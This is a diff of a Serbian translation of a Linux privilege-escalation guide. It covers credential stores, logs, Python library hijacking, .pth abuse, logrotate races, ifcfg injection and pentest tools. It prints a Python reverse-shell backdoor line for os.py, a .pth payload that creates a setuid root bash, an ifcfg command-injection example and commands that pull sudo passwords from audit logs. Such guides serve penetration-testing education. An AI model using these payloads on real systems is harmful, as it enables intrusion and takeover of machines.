-Ako je datoteka `/etc/guacamole/guacamole.properties` čitljiva, pregledajte njena podešavanja za povezivanje sa bazom podataka `mysql-*`, `postgresql-*` ili `sqlserver-*`. Ako je nalog ovlašćen da čita Guacamole JDBC tabele, `guacamole_connection_parameter` može da sadrži sačuvane vrednosti za SSH `username`, `password`, `private-key` ili `passphrase`. Počnite od ID-jeva veza i naziva parametara, a zatim pregledajte samo relevantne redove; sačuvana vrednost može biti dinamički token ili referenca na vault, a ne tajna koja može ponovo da se upotrebi. Pogledajte [Guacamole JDBC šemu](https://guacamole.apache.org/doc/gug/jdbc-auth-schema.html) i [parametre SSH veze](https://guacamole.apache.org/doc/gug/configuring-guacamole.html).
+Ако је датотека `/etc/guacamole/guacamole.properties` читљива, прегледајте њена подешавања везе са базом података `mysql-*`, `postgresql-*` или `sqlserver-*`. Ако је налог овлашћен да чита Guacamole JDBC табеле, `guacamole_connection_parameter` може да садржи сачуване вредности за SSH: `username`, `password`, `private-key` или `passphrase`. Почните од ID-јева веза и назива параметара, па прегледајте само релевантне редове; сачувана вредност може бити динамички токен или упућивање на трезор, а не тајна која се може поново користити. Погледајте [Guacamole JDBC шему](https://guacamole.apache.org/doc/gug/jdbc-auth-schema.html) и [SSH параметре везе](https://guacamole.apache.org/doc/gug/configuring-guacamole.html).
 
-[Podrazumevana baza podataka alata pswm](https://github.com/Julynx/pswm#usage) čuva šifrovani vault u putanji `~/.local/share/pswm/pswm`. Ako je vault drugog korisnika vidljiv, proverite njegovo vlasništvo i da li vaš nalog zaista može da ga čita. Sama putanja do vault-a ne otkriva akreditive; oporavak njegove glavne lozinke, pronalaženje lozinke naloga koja može ponovo da se upotrebi i potvrda privilegija tog naloga zasebni su koraci.
+[Управљач лозинкама pswm](https://github.com/Julynx/pswm#usage) подразумевано чува шифровани трезор на путањи `~/.local/share/pswm/pswm`. Ако је видљив трезор другог корисника, проверите власништво над њим и да ли ваш налог заиста може да га чита. Сама путања до трезора не открива акредитиве; опоравак главне лозинке, проналажење лозинке налога која се може поново користити и потврда привилегија тог налога засебни су кораци.
 
-[Podrazumevana baza podataka alata Passpie](https://passpie.readthedocs.io/en/latest/faq.html#what-is-a-passpie-database) nalazi se u putanji `~/.passpie/`, sa prstenom ključeva `.keys` i šifrovanim datotekama akreditiva `.pass` u direktorijumima grupa. Vidljiv direktorijum baze podataka samo ukazuje na putanju: potvrdite pristup ključu i relevantnom šifrovanom unosu, proverite da li je potrebna glavna fraza za pristup i utvrdite da li oporavljeni akreditiv pripada nalogu sa većim privilegijama. Passpie podržava i [prilagođene putanje do baza podataka](https://passpie.readthedocs.io/en/latest/getting_started.html#multiple-databases), tako da podrazumevana putanja ne obuhvata sve mogućnosti. Automatizovana enumeracija treba da izlista metapodatke, bez izvoza akreditiva ili ispisivanja materijala ključa.
+[Подразумевана база података алатке Passpie](https://passpie.readthedocs.io/en/latest/faq.html#what-is-a-passpie-database) је `~/.passpie/`, са привеском кључева `.keys` и шифрованим датотекама акредитива `.pass` у директоријумима група. Видљиви директоријум базе података само је назнака путање: потврдите приступ кључу и релевантном шифрованом уносу, проверите да ли је потребна главна лозинка и да ли опорављени акредитив припада налогу са већим привилегијама. Passpie подржава и [прилагођене путање до базе података](https://passpie.readthedocs.io/en/latest/getting_started.html#multiple-databases), тако да подразумевана путања не обухвата све могућности. Аутоматизовано пописивање треба да приказује метаподатке, без извоза акредитива или исписивања материјала кључа.
 
-### Dnevnici
+### <span class="translation-source-anchor" id="logs"></span>Evidencija
 
-Ako možete da čitate dnevnike, možda ćete u njima pronaći **zanimljive/poverljive informacije**. Što je dnevnik čudniji, to će biti zanimljiviji (verovatno).\
-Takođe, neka "**loše**" konfigurisani (sa backdoor-om?) **dnevnici revizije** mogu vam omogućiti da **zabeležite lozinke** u dnevnicima revizije, kao što je objašnjeno u ovom tekstu: [https://www.redsiege.com/blog/2019/05/logging-passwords-on-linux/](https://www.redsiege.com/blog/2019/05/logging-passwords-on-linux/).<sup>[[36]](#references)</sup>
+Ако можете да читате дневнике, можда ћете у њима пронаћи **занимљиве/поверљиве информације**. Што је дневник чуднији, то ће вероватно бити занимљивији.\
+Такође, неки „**лоше**“ конфигурисани (са уметнутим бацкдором?) **дневници ревизије** могу да омогуће **бележење лозинки** у дневнике ревизије, као што је објашњено у овом посту: [https://www.redsiege.com/blog/2019/05/logging-passwords-on-linux/](https://www.redsiege.com/blog/2019/05/logging-passwords-on-linux/).<sup>[[36]](#references)</sup>
 
 ```bash
 aureport --tty | grep -E "su |sudo " | sed -E "s,su|sudo,${C}[1;31m&${C}[0m,g"
 grep -RE 'comm="su"|comm="sudo"' /var/log* 2>/dev/null
 ```
 
-Da biste **čitali logove, grupa** [**adm**](../../user-information/interesting-groups-linux-pe/index.html#adm-group) će biti veoma korisna.
+За **читање дневника, група** [**adm**](../../user-information/interesting-groups-linux-pe/index.html#adm-group) биће веома корисна.
 
-### Shell datoteke
+### <span class="translation-source-anchor" id="shell-files"></span>Датотеке шкољке
 
 ```bash
 ~/.bash_profile # if it exists, read it once when you log in to the shell
@@ -2226,28 +2228,28 @@ Da biste **čitali logove, grupa** [**adm**](../../user-information/interesting-
 ~/.zshrc #zsh shell
 ```
 
-### Generička pretraga kredencijala/regex
+### <span class="translation-source-anchor" id="generic-creds-searchregex"></span>Претрага генеричких акредитива/регуларних израза
 
-Takođe treba da proverite da li postoje fajlovi koji u **nazivu** ili **sadržaju** sadrže reč "**password**", kao i da proverite da li se u logovima nalaze IP adrese i imejl adrese, odnosno regex obrasci za hash vrednosti.\
-Neću ovde navoditi kako se sve to radi, ali ako vas zanima, možete pogledati poslednje provere koje obavlja [**linpeas**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/blob/master/linPEAS/linpeas.sh).
+Такође би требало да потражите датотеке које садрже реч „**password**“ у **називу** или у **садржају**, као и да проверите IP адресе и адресе е-поште у дневницима, или обрасце хешева помоћу регуларних израза.\
+Neću ovde navoditi kako se sve ovo radi, ali ako vas zanima, možete da proverite poslednje provere koje obavlja [**linpeas**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/blob/master/linPEAS/linpeas.sh).
 
-## Fajlovi u koje je moguće pisati
+## <span class="translation-source-anchor" id="writable-files"></span>Datoteke u koje može da se upisuje
 
-### Python library hijacking
+### <span class="translation-source-anchor" id="python-library-hijacking"></span>Otmica Python biblioteke
 
-Ako znate **odakle** će se izvršavati Python skripta i **možete da pišete u** tu fasciklu ili da **menjate Python biblioteke**, možete da izmenite biblioteku OS-a i da je backdoor-ujete (ako možete da pišete u fasciklu iz koje će se izvršavati Python skripta, kopirajte i nalepite biblioteku os.py).
+Ako znate **gde** će se izvršavati Python skripta i **možete da upisujete u** taj direktorijum ili možete da **menjate Python biblioteke**, možete da izmenite biblioteku operativnog sistema i ubacite zadnja vrata u nju (ako možete da upisujete u direktorijum u kojem će se izvršavati Python skripta, kopirajte i nalepite biblioteku os.py).
 
-Da biste **backdoor-ovali biblioteku**, samo dodajte sledeći red na kraj biblioteke os.py (promenite IP i PORT):
+Da biste **ubacili zadnja vrata u biblioteku** , samo dodajte sledeći red na kraj biblioteke os.py (promenite IP i PORT):
 
 ```python
 import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.10.14.14",5678));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);
 ```
 
-#### Upisiv `.pth` koji obrađuje `site.addsitedir()`
+#### <span class="translation-source-anchor" id="writable-pth-processed-by-siteaddsitedir"></span>Datoteka `.pth` u koju može da se upisuje, a koju obrađuje `site.addsitedir()`
 
-Nemojte tretirati `site.addsitedir(DIR)` kao ekvivalent za `sys.path.append(DIR)`. Ova funkcija takođe obrađuje svaku datoteku `*.pth` u direktorijumu `DIR`. Linija koja počinje sa `import`, iza kog sledi razmak ili tabulator, izvršava se kao Python kod. Linije sa putanjama se umesto toga razrešavaju relativno u odnosu na direktorijum site i dodaju samo ako te putanje postoje.<sup>[[38]](#references)</sup>
+Nemojte smatrati da je `site.addsitedir(DIR)` isto što i `sys.path.append(DIR)`. Ona takođe obrađuje svaku datoteku `*.pth` u direktorijumu `DIR`. Red koji počinje sa `import`, iza kojeg sledi razmak ili tabulator, izvršava se kao Python kôd. Redovi sa putanjama se, umesto toga, razrešavaju u odnosu na direktorijum site i dodaju se samo ako postoje.<sup>[[38]](#references)</sup>
 
-Ovo dovodi do eskalacije privilegija kada Python program za čije pokretanje je dozvoljen `sudo`, ili neki drugi program sa povišenim privilegijama, pozove `site.addsitedir()` nad direktorijumom u koji trenutni korisnik ili neka od njegovih grupa mogu da upisuju. Kod iz `.pth` datoteke izvršava se dok program sa povišenim privilegijama podešava svoju putanju za uvoz, pre nego što se pokrene njegova uobičajena radnja.<sup>[[38]](#references)[[39]](#references)</sup>
+Ovo dovodi do eskalacije privilegija kada program sa privilegijama, koji sme da se pokreće pomoću sudo-a ili na drugi način, pozove `site.addsitedir()` nad direktorijumom u koji trenutni korisnik ili neka od njegovih grupa mogu da upisuju. Kôd iz datoteke `.pth` izvršava se dok privilegovani program podešava svoju putanju za uvoz, pre nego što se pokrene njegova uobičajena radnja.<sup>[[38]](#references)[[39]](#references)</sup>
 
 ```bash
 # Find explicit consumers and inspect every selected directory's ownership
@@ -2260,7 +2262,7 @@ printf '%s\n' "import os; os.system('id')" > /opt/app/plugins/dev/probe.pth
 sudo /usr/bin/python3 /opt/app/controller.py status
 ```
 
-Izvršni sadržaj `.pth` datoteke mora stati u jedan red, ali tačka-zarez omogućava više naredbi. Na primer, putanja izvršavanja kao root može da napravi setuid kopiju Bash-a; pokrenite Bash sa `-p` kako bi sačuvao efektivni ID.<sup>[[39]](#references)</sup>
+Izvršni sadržaj datoteke `.pth` mora da stane u jedan red, ali tačka-zarez omogućava navođenje više naredbi. Na primer, putanja izvršavanja sa privilegijama root može da napravi kopiju Bash-a sa setuid bitom; pokrenite Bash sa opcijom `-p` kako bi zadržao svoj efektivni ID.<sup>[[39]](#references)</sup>
 
 ```bash
 printf '%s\n' "import os; os.system('cp /bin/bash /tmp/rootshell; chmod 4755 /tmp/rootshell')" \
@@ -2269,30 +2271,30 @@ sudo /usr/bin/python3 /opt/app/controller.py status
 /tmp/rootshell -p
 ```
 
-Opcija `-S` samo onemogućava Python-ovu automatsku inicijalizaciju `site`. Ne štiti program koji eksplicitno uvozi `site` i poziva `site.addsitedir()`. Uklonite direktorijume u koje napadač može da upisuje iz privilegovanih putanja za uvoz i zahtevajte da direktorijum i njegove `.pth` datoteke budu u vlasništvu privilegovanog administratora i da samo on može da upisuje u njih.<sup>[[38]](#references)[[39]](#references)</sup>
+Opcija `-S` samo onemogućava automatsku Python inicijalizaciju modula `site`. Ona ne štiti program koji izričito uveze `site` i pozove `site.addsitedir()`. Uklonite direktorijume u koje napadač može da upisuje iz privilegovanih putanja za uvoz i zahtevajte da direktorijum i njegove datoteke `.pth` budu u vlasništvu privilegovanog administratora i da samo on može da upisuje u njih.<sup>[[38]](#references)[[39]](#references)</sup>
 
-### Eksploatacija logrotate-a
+### <span class="translation-source-anchor" id="logrotate-exploitation"></span>Eksploatacija logrotate-a
 
-Privilegovani `logrotate` zadatak može da napravi putanju za upis u datoteke drugog korisnika kada zaista rotira log ispod direktorijuma koji korisnik sa nižim privilegijama može da zameni ili preusmeri tokom rotacije. Sam log u koji može da se upisuje samo je trag. Potvrdite tačno aktivno pravilo i njegove direktive `create`, `olddir` i `su`; efektivni identitet planera zadataka; dozvole za upis i pretragu nad roditeljskim direktorijumom loga; i da li instalirana verzija i pravila dozvoljavaju promenu odredišta. Da bi upis u startup datoteku doveo do izvršavanja komandi, kasnija privilegovana shell sesija mora i da učita dobijenu datoteku. Pregledajte raspored, pravilo, verziju/paketiranje i metapodatke putanje bez pokretanja rotacije ili pokušaja da izazovete race condition.
+Privilegovani zadatak `logrotate` može da omogući upisivanje datoteke između korisnika kada zaista rotira dnevnik u direktorijumu koji korisnik sa nižim privilegijama može da zameni ili preusmeri tokom rotacije. Sama činjenica da može da se upisuje u dnevnik samo je nagoveštaj. Potvrdite tačno aktivno pravilo i njegove direktive `create`, `olddir` i `su`; efektivni identitet planera zadataka; prava upisivanja i pretraživanja nad nadređenim direktorijumom dnevnika; kao i to da li instalirana verzija i pravila dozvoljavaju promenu odredišta. Da bi upisivanje u datoteku za pokretanje dovelo do izvršavanja naredbi, kasnije pokrenuta privilegovana ljuska mora i da učita nastalu datoteku. Pregledajte raspored, pravilo, verziju/paket i metapodatke putanje, bez pokretanja rotacije ili pokušaja da izazovete trku.
 
 > [!TIP]
-> Nemojte smatrati `3.18.0` ili bilo koji niz verzije sam po sebi granicom iskoristivosti. [Dnevnik promena upstream projekta](https://github.com/logrotate/logrotate/blob/main/ChangeLog.md) beleži ojačanu zaštitu direktorijuma i symlink-ova u više izdanja, a distribucije mogu da prenesu ispravke i u starije verzije. [Upstream priručnik](https://github.com/logrotate/logrotate/blob/main/logrotate.8.in) preporučuje `su` kada root rotira logove u direktorijumima pod kontrolom neprivilegovanih korisnika; proverite efektivno pravilo i stvarno ponašanje.
+> Nemojte smatrati da je `3.18.0`, niti bilo koji niz verzije, sam po sebi granica za procenu mogućnosti eksploatacije. [Dnevnik izmena izvornog projekta](https://github.com/logrotate/logrotate/blob/main/ChangeLog.md) beleži ojačavanje zaštite direktorijuma i simboličkih veza u više izdanja, a distribucije mogu da prenesu ispravke u starije verzije. [Priručnik izvornog projekta](https://github.com/logrotate/logrotate/blob/main/logrotate.8.in) preporučuje direktivu `su` kada root rotira dnevnike u direktorijumima kojima upravljaju korisnici bez privilegija; proverite efektivno pravilo i stvarno ponašanje.
 
 Detaljnije informacije o ranjivosti možete pronaći na ovoj stranici: [https://tech.feedyourhead.at/content/details-of-a-logrotate-race-condition](https://tech.feedyourhead.at/content/details-of-a-logrotate-race-condition).<sup>[[37]](#references)</sup>
 
-Ovu ranjivost možete iskoristiti pomoću [**logrotten**](https://github.com/whotwagner/logrotten).
+Ovu ranjivost možete da iskoristite pomoću alata [**logrotten**](https://github.com/whotwagner/logrotten).
 
-Ova ranjivost je veoma slična ranjivosti [**CVE-2016-1247**](https://www.cvedetails.com/cve/CVE-2016-1247/) **(nginx logovi),** zato, kad god utvrdite da možete da menjate logove, proverite ko njima upravlja i da li možete da eskalirate privilegije tako što ćete logove zameniti symlink-ovima.
+Ова рањивост је веома слична рањивости [**CVE-2016-1247**](https://www.cvedetails.com/cve/CVE-2016-1247/) **(nginx евиденције),** па кад год откријете да можете да мењате евиденције, проверите ко управља њима и да ли можете да повећате привилегије тако што ћете заменити евиденције симболичким везама.
 
-### /etc/sysconfig/network-scripts/ (Centos/Redhat)
+### <span class="translation-source-anchor" id="etcsysconfignetwork-scripts-centosredhat"></span>/etc/sysconfig/network-scripts/ (CentOS/Red Hat)
 
-**Referenca za ranjivost:** [**https://vulmon.com/exploitdetails?qidtp=maillist_fulldisclosure\&qid=e026a0c5f83df4fd532442e1324ffa4f**](https://vulmon.com/exploitdetails?qidtp=maillist_fulldisclosure&qid=e026a0c5f83df4fd532442e1324ffa4f).<sup>[[20]](#references)</sup>
+**Референца рањивости:** [**https://vulmon.com/exploitdetails?qidtp=maillist_fulldisclosure\&qid=e026a0c5f83df4fd532442e1324ffa4f**](https://vulmon.com/exploitdetails?qidtp=maillist_fulldisclosure&qid=e026a0c5f83df4fd532442e1324ffa4f).<sup>[[20]](#references)</sup>
 
-Datoteka `ifcfg-*` razlog je za proveru ako korisnik sa nižim privilegijama može da je kreira ili menja **i** ako će je privilegovana putanja za aktivaciju mreže pročitati. Potvrdite efektivne dozvole za datoteku i direktorijum, izabrani interfejs, instaliranu implementaciju `ifup`/`ifdown` i ko je poziva. Sama mogućnost upisa u datoteku ne dovodi do izvršavanja. [Red Hat-ov vodič za umrežavanje u RHEL 7](https://docs.redhat.com/en/documentation/red_hat_enterprise_linux/7/html/networking_guide/sec-using_networkmanager_with_sysconfig_files) pravi razliku između zastarelih mrežnih skripti i NetworkManager-a: ovaj drugi sam po sebi ne pokreće prve. [Dokumentacija za RHEL 8](https://docs.redhat.com/en/documentation/red_hat_enterprise_linux/8/html/configuring_and_managing_networking/assembly_legacy-network-scripts-support-in-rhel_configuring-and-managing-networking) navodi da podrazumevani `ifup`/`ifdown` koriste NetworkManager, dok opcioni legacy paket obezbeđuje shell skripte.
+Датотека `ifcfg-*` представља траг који треба проверити када корисник са нижим привилегијама може да је направи или измени **и** када ће привилегована путања за активирање мреже прочитати баш ту датотеку. Проверите стварне дозволе за датотеку и директоријум, изабрани мрежни интерфејс, инсталирану имплементацију `ifup`/`ifdown` и ко је покреће. Само то што је датотека уписива не покреће извршавање. [Водич компаније Red Hat за умрежавање у RHEL-у 7](https://docs.redhat.com/en/documentation/red_hat_enterprise_linux/7/html/networking_guide/sec-using_networkmanager_with_sysconfig_files) прави разлику између застарелих мрежних скрипти и NetworkManager-а: овај други сам по себи не покреће прве. [Документација за RHEL 8](https://docs.redhat.com/en/documentation/red_hat_enterprise_linux/8/html/configuring_and_managing_networking/assembly_legacy-network-scripts-support-in-rhel_configuring-and-managing-networking) наводи да његове подразумеване команде `ifup`/`ifdown` користе NetworkManager, док опциони застарели пакет обезбеђује скрипте љуске.
 
-Na sistemu koji zaista koristi privilegovane legacy skripte, nequoted dodela u `ifcfg-*` datoteci koja se učitava kao shell skripta, kao što je `NAME=`, može da pređe granicu ka izvršavanju koda. Proverite tačan parser, vrednost i putanju aktivacije; nemojte zaključivati da se sadržaj tumači kao shell kod samo na osnovu imena datoteke ili prisustva NetworkManager-a. Wrapper koji je dozvoljen preko sudo-a, upisuje korisnički unos u datoteku `ifcfg-*`, a zatim poziva legacy `ifup`, predstavlja zaseban put do ove granice, čak i kada pozivalac ne može direktno da menja datoteku.
+На систему који заиста користи привилеговане застареле скрипте, додела у датотеци `ifcfg-*` без наводника, која се учитава у љуску, као што је `NAME=`, може да пређе границу извршавања кода. Проверите тачан парсер, вредност и путању активације; немојте закључивати да се садржај тумачи као команда љуске само на основу имена датотеке или присуства NetworkManager-а. Омотач команде дозвољен преко sudo-а који уписује улаз корисника у датотеку `ifcfg-*`, а затим позива застарели `ifup`, представља засебан пут до ове границе чак и када корисник не може директно да уређује датотеку.
 
-Na primer: _/etc/sysconfig/network-scripts/ifcfg-1337_
+На пример: _/etc/sysconfig/network-scripts/ifcfg-1337_
 
 ```bash
 NAME=Network /bin/id
@@ -2300,26 +2302,26 @@ ONBOOT=yes
 DEVICE=eth0
 ```
 
-(_Imajte na umu razmak između Network i /bin/id_)
+(_Обратите пажњу на размак између Network и /bin/id_)
 
-### **init, init.d, systemd i rc.d**
+### <span class="translation-source-anchor" id="init-initd-systemd-and-rcd"></span>**init, init.d, systemd и rc.d**
 
-Direktorijum `/etc/init.d` sadrži **skripte** za System V init (SysVinit), **klasični Linux sistem za upravljanje servisima**. Uključuje skripte za `start`, `stop`, `restart`, a ponekad i `reload` servisa. Mogu se izvršavati direktno ili putem simboličkih veza u `/etc/rc?.d/`. Alternativna putanja u Redhat sistemima je `/etc/rc.d/init.d`.
+Директоријум `/etc/init.d` садржи **скрипте** за System V init (SysVinit), **класични систем за управљање услугама у Linux-у**. Он обухвата скрипте за `start`, `stop`, `restart`, а понекад и `reload` услуга. Оне се могу извршавати директно или преко симболичких веза у директоријуму `/etc/rc?.d/`. У системима Red Hat-а алтернативна путања је `/etc/rc.d/init.d`.
 
-S druge strane, `/etc/init` povezan je sa **Upstart**, novijim sistemom za **upravljanje servisima** koji je uveo Ubuntu i koristi konfiguracione datoteke za zadatke upravljanja servisima. Uprkos prelasku na Upstart, SysVinit skripte se i dalje koriste uporedo sa Upstart konfiguracijama zbog sloja kompatibilnosti u Upstartu.
+С друге стране, `/etc/init` је повезан са **Upstart-ом**, новијим системом за **управљање услугама** који је увео Ubuntu и који користи конфигурационе датотеке за задатке управљања услугама. Упркос преласку на Upstart, SysVinit скрипте се и даље користе упоредо са Upstart конфигурацијама захваљујући слоју компатибилности у Upstart-у.
 
-**systemd** se pojavio kao moderan sistem za inicijalizaciju i upravljanje servisima, sa naprednim funkcijama kao što su pokretanje demona na zahtev, upravljanje automatskim montiranjem i snimci stanja sistema. Datoteke organizuje u `/usr/lib/systemd/` za pakete distribucije i `/etc/systemd/system/` za izmene administratora, čime pojednostavljuje administraciju sistema.<sup>[[21]](#references)</sup>
+**systemd** се појављује као савремен систем за иницијализацију и управљање услугама, са напредним могућностима као што су покретање демона на захтев, управљање аутоматским монтирањем и снимци стања система. Датотеке распоређује у `/usr/lib/systemd/` за пакете дистрибуције и у `/etc/systemd/system/` за измене администратора, чиме поједностављује администрацију система.<sup>[[21]](#references)</sup>
 
-## Ostali trikovi
+## <span class="translation-source-anchor" id="other-tricks"></span>Други трикови
 
-### Eskalacija privilegija preko NFS
+### <span class="translation-source-anchor" id="nfs-privilege-escalation"></span>Повећање привилегија преко NFS-а
 
 
 {{#ref}}
 ../../interesting-files-permissions/nfs-no_root_squash-misconfiguration-pe.md
 {{#endref}}
 
-### Izlazak iz ograničenih shell-ova
+### <span class="translation-source-anchor" id="escaping-from-restricted-shells"></span>Излазак из ограничених љуски
 
 
 {{#ref}}
@@ -2333,90 +2335,90 @@ S druge strane, `/etc/init` povezan je sa **Upstart**, novijim sistemom za **upr
 ../../../network-services-pentesting/cisco-sd-wan-manager-local-privilege-escalation.md
 {{#endref}}
 
-## Android rooting okviri: zloupotreba manager-channel-a
+## <span class="translation-source-anchor" id="android-rooting-frameworks-manager-channel-abuse"></span>Okviri za rutovanje Androida: zloupotreba kanala upravljača
 
-Android rooting okviri obično kače syscall kako bi userspace manager-u omogućili pristup privilegovanim funkcijama kernela. Slaba autentifikacija manager-a (npr. provere potpisa zasnovane na redosledu FD-ova ili loše šeme lozinki) može lokalnoj aplikaciji omogućiti da se predstavlja kao manager i dobije root privilegije na već root-ovanim uređajima. Više informacija i detalje o eksploataciji možete pronaći ovde:
+Okviri za rutovanje Androida obično presreću sistemski poziv kako bi upravljaču u korisničkom prostoru izložili privilegovane funkcije jezgra. Slaba autentifikacija upravljača (npr. provere potpisa zasnovane na redosledu FD-ova ili loše šeme lozinki) može lokalnoj aplikaciji omogućiti da se predstavi kao upravljač i dobije root privilegije na već rutovanim uređajima. Više informacija i detalji o eksploataciji:
 
 
 {{#ref}}
 ../../../mobile-pentesting/android-app-pentesting/android-rooting-frameworks-manager-auth-bypass-syscall-hook.md
 {{#endref}}
 
-## Otkrivanje VMware Tools servisa i LPE (CWE-426) preko exec-a zasnovanog na regex-u (CVE-2025-41244)
+## <span class="translation-source-anchor" id="vmware-tools-service-discovery-lpe-cwe-426-via-regex-based-exec-cve-2025-41244"></span>LPE kroz otkrivanje usluge VMware Tools (CWE-426) pomoću izvršavanja zasnovanog na regex-u (CVE-2025-41244)
 
-Otkrivanje servisa zasnovano na regex-u u VMware Tools/Aria Operations može izdvojiti putanju do binarne datoteke iz komandnih linija procesa i izvršiti je sa argumentom -v u privilegovanom kontekstu. Permisivni obrasci (npr. oni koji koriste \S) mogu da odgovaraju listener-ima koje je napadač smestio na lokacije sa dozvolom upisa (npr. /tmp/httpd), što može dovesti do izvršavanja kao root (CWE-426 Untrusted Search Path).<sup>[[27]](#references)</sup>
+Otkrivanje usluga zasnovano na regex-u u VMware Tools/Aria Operations može da izdvoji putanju do binarne datoteke iz komandnih linija procesa i izvrši je uz -v u privilegovanom kontekstu. Previše permisivni obrasci (npr. oni koji koriste \S) mogu da podudaraju napadačeve procese koji osluškuju, a postavljeni su na lokacijama sa mogućnošću upisa (npr. /tmp/httpd), što dovodi do izvršavanja kao root (CWE-426, nepouzdana putanja pretrage).<sup>[[27]](#references)</sup>
 
-Više informacija i uopšteni obrazac primenljiv na druge sisteme za otkrivanje/nadgledanje možete pronaći ovde:
+Više informacija i uopšteni obrazac primenljiv na druge sisteme za otkrivanje/nadgledanje potražite ovde:
 
 {{#ref}}
 ../../main-system-information/kernel-lpe-cves/vmware-tools-service-discovery-untrusted-search-path-cve-2025-41244.md
 {{#endref}}
 
-## Bezbednosne zaštite kernela
+## <span class="translation-source-anchor" id="kernel-security-protections"></span>Bezbednosne zaštite jezgra
 
 - [https://github.com/a13xp0p0v/kconfig-hardened-check](https://github.com/a13xp0p0v/kconfig-hardened-check)
 - [https://github.com/a13xp0p0v/linux-kernel-defence-map](https://github.com/a13xp0p0v/linux-kernel-defence-map)
 
-## Dodatna pomoć
+## <span class="translation-source-anchor" id="more-help"></span>Додатна помоћ
 
-[Static impacket binaries](https://github.com/ropnop/impacket_static_binaries)
+[Статичке извршне датотеке Impacket-а](https://github.com/ropnop/impacket_static_binaries)
 
-## Linux/Unix alati za eskalaciju privilegija
+## <span class="translation-source-anchor" id="linuxunix-privesc-tools"></span>Alati za eskalaciju privilegija na Linux/Unix sistemima
 
-### **Najbolji alat za pronalaženje lokalnih vektora eskalacije privilegija na Linuxu:** [**LinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/linPEAS)
+### <span class="translation-source-anchor" id="best-tool-to-look-for-linux-local-privilege-escalation-vectors-linpeas"></span>**Najbolji alat za pronalaženje načina za lokalnu eskalaciju privilegija na Linuxu:** [**LinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/linPEAS)
 
 **LinEnum**: [https://github.com/rebootuser/LinEnum](https://github.com/rebootuser/LinEnum)(opcija -t)\
-**Enumy**: [https://github.com/luke-goddard/enumy](https://github.com/luke-goddard/enumy)\
-**Unix Privesc Check:** [http://pentestmonkey.net/tools/audit/unix-privesc-check](http://pentestmonkey.net/tools/audit/unix-privesc-check)\
-**Linux Priv Checker:** [www.securitysift.com/download/linuxprivchecker.py](http://www.securitysift.com/download/linuxprivchecker.py)\
+**Пребројавачи**: [https://github.com/luke-goddard/enumy](https://github.com/luke-goddard/enumy)\
+**Provera eskalacije privilegija na Unixu:** [http://pentestmonkey.net/tools/audit/unix-privesc-check](http://pentestmonkey.net/tools/audit/unix-privesc-check)\
+**Provera privilegija na Linuxu:** [www.securitysift.com/download/linuxprivchecker.py](http://www.securitysift.com/download/linuxprivchecker.py)\
 **BeeRoot:** [https://github.com/AlessandroZ/BeRoot/tree/master/Linux](https://github.com/AlessandroZ/BeRoot/tree/master/Linux)\
-**Kernelpop:** Ispisivanje kernel ranjivosti na Linuxu i MAC-u [https://github.com/spencerdodd/kernelpop](https://github.com/spencerdodd/kernelpop)\
-**Mestaploit:** _**multi/recon/local_exploit_suggester**_\
-**Linux Exploit Suggester:** [https://github.com/mzet-/linux-exploit-suggester](https://github.com/mzet-/linux-exploit-suggester)\
+**Kernelpop:** Popisuje ranjivosti jezgra u Linuxu i macOS-u [https://github.com/spencerdodd/kernelpop](https://github.com/spencerdodd/kernelpop)\
+**Metasploit:** _**multi/recon/local_exploit_suggester**_\
+**Predlagač Linux eksploita:** [https://github.com/mzet-/linux-exploit-suggester](https://github.com/mzet-/linux-exploit-suggester)\
 **EvilAbigail (fizički pristup):** [https://github.com/GDSSecurity/EvilAbigail](https://github.com/GDSSecurity/EvilAbigail)\
 **Zbirka dodatnih skripti**: [https://github.com/1N3/PrivEsc](https://github.com/1N3/PrivEsc)
 
 
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [0xdf – HTB Planning (eskalacija privilegija preko Crontab UI-ja, ponovna upotreba zip -P akreditiva)](https://0xdf.gitlab.io/2025/09/13/htb-planning.html)
-- [2] [0xdf – HTB Era: falsifikovani .text_sig payload za cron-om pokrenuti monitor](https://0xdf.gitlab.io/2025/11/29/htb-era.html)
-- [3] [0xdf – Holiday Hack Challenge 2025: zaobilaženje Neighborhood Watch-a (otimanje sudo env_keep PATH-a)](https://0xdf.gitlab.io/holidayhack2025/act1/neighborhood-watch)
+- [1] [0xdf – HTB Planning (eskalacija privilegija putem Crontab UI-ja, ponovna upotreba kredencijala za zip -P)](https://0xdf.gitlab.io/2025/09/13/htb-planning.html)
+- [2] [0xdf – HTB Era: falsifikovani .text_sig sadržaj za monitor koji se izvršava putem cron-a](https://0xdf.gitlab.io/2025/11/29/htb-era.html)
+- [3] [0xdf – Holiday Hack Challenge 2025: Zaobilaženje Neighborhood Watch-a (otmica sudo env_keep PATH)](https://0xdf.gitlab.io/holidayhack2025/act1/neighborhood-watch)
 - [4] [alseambusher/crontab-ui](https://github.com/alseambusher/crontab-ui)
-- [5] [Osnove eskalacije privilegija na Linuxu](https://blog.g0tmi1k.com/2011/08/basic-linux-privilege-escalation/)
-- [6] [Vodič za eskalaciju privilegija na Linuxu](https://payatu.com/guide-linux-privilege-escalation/)
-- [7] [Napad i odbrana: tehnike eskalacije privilegija na Linuxu iz 2016. godine](https://pen-testing.sans.org/resources/papers/gcih/attack-defend-linux-privilege-escalation-techniques-2016-152744)
+- [5] [Osnove eskalacije privilegija u Linuxu](https://blog.g0tmi1k.com/2011/08/basic-linux-privilege-escalation/)
+- [6] [Vodič za eskalaciju privilegija u Linuxu](https://payatu.com/guide-linux-privilege-escalation/)
+- [7] [Napad i odbrana: tehnike eskalacije privilegija u Linuxu iz 2016.](https://pen-testing.sans.org/resources/papers/gcih/attack-defend-linux-privilege-escalation-techniques-2016-152744)
 - [8] [Niko ne očekuje izvršavanje komandi!](http://0x90909090.blogspot.com/2015/07/no-one-expect-command-execution.html)
-- [9] [Sudo (LD_PRELOAD) (eskalacija privilegija na Linuxu)](https://touhidshaikh.com/blog/?p=827)
+- [9] [Sudo (LD_PRELOAD) (eskalacija privilegija u Linuxu)](https://touhidshaikh.com/blog/?p=827)
